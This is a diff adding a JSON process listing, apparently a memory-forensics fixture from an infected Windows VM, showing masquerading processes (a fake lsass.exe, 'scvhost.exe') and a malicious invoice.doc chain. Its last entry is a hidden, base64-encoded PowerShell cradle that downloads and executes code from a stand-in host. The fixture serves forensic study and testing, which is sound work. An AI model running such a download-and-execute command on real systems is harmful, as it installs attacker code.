@@ -1,0 +1,189 @@
+
+[
+  {
+    "Args": "Required memory at 0x7fffffd5024 is not valid (process exited?)",
+    "PID": 4,
+    "Process": "System",
+    "__children": []
+  },
+  {
+    "Args": "\\SystemRoot\\System32\\smss.exe",
+    "PID": 268,
+    "Process": "smss.exe",
+    "__children": []
+  },
+  {
+    "Args": "%SystemRoot%\\system32\\csrss.exe ObjectDirectory=\\Windows",
+    "PID": 352,
+    "Process": "csrss.exe",
+    "__children": []
+  },
+  {
+    "Args": "wininit.exe",
+    "PID": 400,
+    "Process": "wininit.exe",
+    "__children": []
+  },
+  {
+    "Args": "%SystemRoot%\\system32\\csrss.exe ObjectDirectory=\\Windows",
+    "PID": 412,
+    "Process": "csrss.exe",
+    "__children": []
+  },
+  {
+    "Args": "winlogon.exe",
+    "PID": 460,
+    "Process": "winlogon.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\services.exe",
+    "PID": 500,
+    "Process": "services.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\lsass.exe",
+    "PID": 516,
+    "Process": "lsass.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\lsm.exe",
+    "PID": 524,
+    "Process": "lsm.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k DcomLaunch",
+    "PID": 620,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k RPCSS",
+    "PID": 700,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k LocalServiceNetworkRestricted",
+    "PID": 780,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\svchost.exe -k netsvcs",
+    "PID": 820,
+    "Process": "svchost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\spoolsv.exe",
+    "PID": 1100,
+    "Process": "spoolsv.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\VBoxService.exe",
+    "PID": 1160,
+    "Process": "VBoxService.ex",
+    "__children": []
+  },
+  {
+    "Args": "\"taskhost.exe\"",
+    "PID": 1800,
+    "Process": "taskhost.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Windows\\system32\\Dwm.exe\"",
+    "PID": 1900,
+    "Process": "dwm.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\Explorer.EXE",
+    "PID": 1920,
+    "Process": "explorer.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Windows\\System32\\VBoxTray.exe\"",
+    "PID": 2010,
+    "Process": "VBoxTray.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\system32\\SearchIndexer.exe /Embedding",
+    "PID": 2100,
+    "Process": "SearchIndexer.",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Program Files\\Internet Explorer\\iexplore.exe\"",
+    "PID": 2200,
+    "Process": "iexplore.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Program Files (x86)\\Internet Explorer\\IEXPLORE.EXE\" SCODEF:2200 CREDAT:79873",
+    "PID": 2300,
+    "Process": "iexplore.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Windows\\system32\\cmd.exe\"",
+    "PID": 2400,
+    "Process": "cmd.exe",
+    "__children": []
+  },
+  {
+    "Args": "\\??\\C:\\Windows\\system32\\conhost.exe",
+    "PID": 2410,
+    "Process": "conhost.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Windows\\system32\\NOTEPAD.EXE\" C:\\Users\\alice\\notes.txt",
+    "PID": 2600,
+    "Process": "notepad.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Users\\alice\\Desktop\\DumpIt.exe\"",
+    "PID": 2900,
+    "Process": "DumpIt.exe",
+    "__children": []
+  },
+  {
+    "Args": "\\??\\C:\\Windows\\system32\\conhost.exe",
+    "PID": 2910,
+    "Process": "conhost.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Users\\Public\\lsass.exe",
+    "PID": 3100,
+    "Process": "lsass.exe",
+    "__children": []
+  },
+  {
+    "Args": "C:\\Windows\\scvhost.exe -k netsvcs",
+    "PID": 3200,
+    "Process": "scvhost.exe",
+    "__children": []
+  },
+  {
+    "Args": "\"C:\\Program Files\\Microsoft Office\\Office14\\WINWORD.EXE\" /n \"C:\\Users\\alice\\Downloads\\invoice.doc\"",
+    "PID": 3300,
+    "Process": "WINWORD.EXE",
+    "__children": []
+  },
+  {
+    "Args": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQAuADIALgAzAC4ANAAvAGEAJwApAA==",
+    "PID": 3400,
+    "Process": "powershell.exe",
+    "__children": []
+  }
+]
